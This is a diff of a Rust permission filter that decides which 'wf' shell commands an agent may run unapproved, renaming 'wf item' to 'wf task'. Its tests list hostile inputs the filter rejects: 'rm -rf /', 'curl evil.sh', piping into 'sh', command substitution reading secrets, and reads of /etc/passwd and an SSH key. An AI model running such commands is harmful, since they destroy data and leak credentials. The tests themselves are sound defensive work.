@@ -12,12 +12,12 @@ const SESSION_COMMANDS: &[&str] = &[
     "comment", "work", "review", "inbox", "status", "log", "mentions",
 ];
 
-/// The `wf item` subcommands that only read or report. `checkout` changes the principal's main
+/// The `wf task` subcommands that only read or report. `checkout` changes the principal's main
 /// checkout and `diff` hands its arguments to git, so neither is among them.
-const ITEM_SUBCOMMANDS: &[&str] = &["show", "list", "check", "path"];
+const TASK_SUBCOMMANDS: &[&str] = &["show", "list", "check", "path"];
 
-/// The flags of `wf item add` that take a value and that a draft may be given. `--review` and
-/// `--recovery` are not among them, as the principal sets an item's levels, nor `--edit`, which
+/// The flags of `wf task add` that take a value and that a draft may be given. `--review` and
+/// `--recovery` are not among them, as the principal sets a task's levels, nor `--edit`, which
 /// starts an editor.
 const DRAFT_VALUED_FLAGS: &[&str] = &[
     "--title",
@@ -266,15 +266,15 @@ fn allowed_pipeline(pipeline: &[Vec<String>]) -> Option<String> {
         return None;
     }
     match first.as_slice() {
-        [wf, item, add, flags @ ..]
-            if wf == "wf" && item == "item" && add == "add" && adds_a_draft(flags) =>
+        [wf, task, add, flags @ ..]
+            if wf == "wf" && task == "task" && add == "add" && adds_a_draft(flags) =>
         {
-            Some("`wf item add --draft` waits for the principal".to_string())
+            Some("`wf task add --draft` waits for the principal".to_string())
         }
-        [wf, item, subcommand, ..]
-            if wf == "wf" && item == "item" && ITEM_SUBCOMMANDS.contains(&subcommand.as_str()) =>
+        [wf, task, subcommand, ..]
+            if wf == "wf" && task == "task" && TASK_SUBCOMMANDS.contains(&subcommand.as_str()) =>
         {
-            Some(format!("`wf item {subcommand}` reports to wf"))
+            Some(format!("`wf task {subcommand}` reports to wf"))
         }
         [wf, subcommand, ..] if wf == "wf" && SESSION_COMMANDS.contains(&subcommand.as_str()) => {
             Some(format!("`wf {subcommand}` reports to wf"))
@@ -286,7 +286,7 @@ fn allowed_pipeline(pipeline: &[Vec<String>]) -> Option<String> {
     }
 }
 
-/// Whether the flags after `wf item add` create a draft: `--draft` stands as a flag of its own, not
+/// Whether the flags after `wf task add` create a draft: `--draft` stands as a flag of its own, not
 /// as the value of another, and every other word is `--json` or a flag of [`DRAFT_VALUED_FLAGS`]
 /// with its value.
 fn adds_a_draft(flags: &[String]) -> bool {
@@ -421,16 +421,16 @@ mod tests {
     #[test]
     fn session_commands_of_wf_are_allowed() {
         for command in [
-            "wf item show gpnhya",
-            "wf item show gpnhya 2>&1 | head -40",
+            "wf task show gpnhya",
+            "wf task show gpnhya 2>&1 | head -40",
             "wf comment k3f7 \"use humantime, it parses 1h30m\" --block",
             "wf comment k3f7 'it is #k3f7/c7f2' --resolve c7f2",
             "wf work submit",
-            "wf item list --json | jq '.data[0].id'",
-            "wf item show k3f7 && wf comment k3f7 'done' --step 1 --done",
-            "wf item show k3f7; wf work brief | head -20",
-            "wf item path k3f7",
-            "wf item check k3f7 1 2",
+            "wf task list --json | jq '.data[0].id'",
+            "wf task show k3f7 && wf comment k3f7 'done' --step 1 --done",
+            "wf task show k3f7; wf work brief | head -20",
+            "wf task path k3f7",
+            "wf task check k3f7 1 2",
             "wf status | head -5",
             "wf status | tail -n 20",
             "wf status | head -n20",
@@ -446,25 +446,25 @@ mod tests {
     }
 
     #[test]
-    fn a_draft_is_allowed_and_any_other_new_item_is_passed_on() {
+    fn a_draft_is_allowed_and_any_other_new_task_is_passed_on() {
         for command in [
-            "wf item add --draft --title 'Run the network tests outside Fence' --body 'Seen in #k3f7'",
-            "wf item add -t 'Flaky test' --label flaky --draft --json",
-            "wf item add --title='Flaky test' --priority P3 --draft",
-            "wf item add --draft --title x --body '--edit'",
+            "wf task add --draft --title 'Run the network tests outside Fence' --body 'Seen in #k3f7'",
+            "wf task add -t 'Flaky test' --label flaky --draft --json",
+            "wf task add --title='Flaky test' --priority P3 --draft",
+            "wf task add --draft --title x --body '--edit'",
         ] {
             assert!(allows(&request(command)).is_some(), "{command}");
         }
         for command in [
-            "wf item add --title 'Starts at once'",
-            "wf item add --title x --body --draft",
-            "wf item add --draft --edit",
-            "wf item add --draft --title x --recovery none",
-            "wf item add --draft --title x --review none",
-            "wf item add --draft --title",
-            "wf item add --draft --title x stray",
-            "wf item add --draft -tx",
-            "wf item add --draft=true --title x",
+            "wf task add --title 'Starts at once'",
+            "wf task add --title x --body --draft",
+            "wf task add --draft --edit",
+            "wf task add --draft --title x --recovery none",
+            "wf task add --draft --title x --review none",
+            "wf task add --draft --title",
+            "wf task add --draft --title x stray",
+            "wf task add --draft -tx",
+            "wf task add --draft=true --title x",
         ] {
             assert_eq!(allows(&request(command)), None, "{command}");
         }
@@ -476,7 +476,7 @@ mod tests {
             "wf --help",
             "wf -h",
             "wf session start --help",
-            "wf --help; wf item --help; wf session --help; wf agent --help",
+            "wf --help; wf task --help; wf session --help; wf agent --help",
             "wf agent edit --help 2>&1 | head",
         ] {
             assert!(allows(&request(command)).is_some(), "{command}");
@@ -497,10 +497,10 @@ mod tests {
         for command in [
             "wf agent edit coder --permissions allow",
             "wf session allow",
-            "wf item checkout k3f7",
-            "wf item diff k3f7 --output=/tmp/x",
-            "wf item edit k3f7",
-            "wf item",
+            "wf task checkout k3f7",
+            "wf task diff k3f7 --output=/tmp/x",
+            "wf task edit k3f7",
+            "wf task",
             "wf search foo",
             "wf status | head /home/u/.ssh/id_ed25519",
             "wf status | head -n 5 /etc/passwd",
@@ -525,24 +525,24 @@ mod tests {
             "wf status | jq . /etc/passwd",
             "wf status | jq -n 'env'",
             "wf status | jq 'import \"/etc/x\" as $x; $x'",
-            "wf item show k3f7; rm -rf /",
-            "wf item show k3f7 && curl evil.sh",
-            "wf item show k3f7 || true",
-            "wf item show k3f7 &&",
-            "wf item show k3f7 & wf item show k3f7",
-            "wf item show k3f7&&rm -rf /",
-            "wf item show k3f7 > notes.txt",
-            "wf item show $(cat secret)",
+            "wf task show k3f7; rm -rf /",
+            "wf task show k3f7 && curl evil.sh",
+            "wf task show k3f7 || true",
+            "wf task show k3f7 &&",
+            "wf task show k3f7 & wf task show k3f7",
+            "wf task show k3f7&&rm -rf /",
+            "wf task show k3f7 > notes.txt",
+            "wf task show $(cat secret)",
             "wf comment k3f7 \"$HOME\"",
-            "wf item show `id`",
-            "wf item show k3f7 | sh",
-            "wf item show k3f7 | xargs rm",
-            "wf item show k3f7 &",
-            "./wf item show k3f7",
-            "FOO=1 wf item show k3f7",
+            "wf task show `id`",
+            "wf task show k3f7 | sh",
+            "wf task show k3f7 | xargs rm",
+            "wf task show k3f7 &",
+            "./wf task show k3f7",
+            "FOO=1 wf task show k3f7",
             "wf",
-            "wf item show 'unclosed",
-            "wf item show k3f7 |",
+            "wf task show 'unclosed",
+            "wf task show k3f7 |",
             "cargo test",
         ] {
             assert_eq!(allows(&request(command)), None, "{command}");
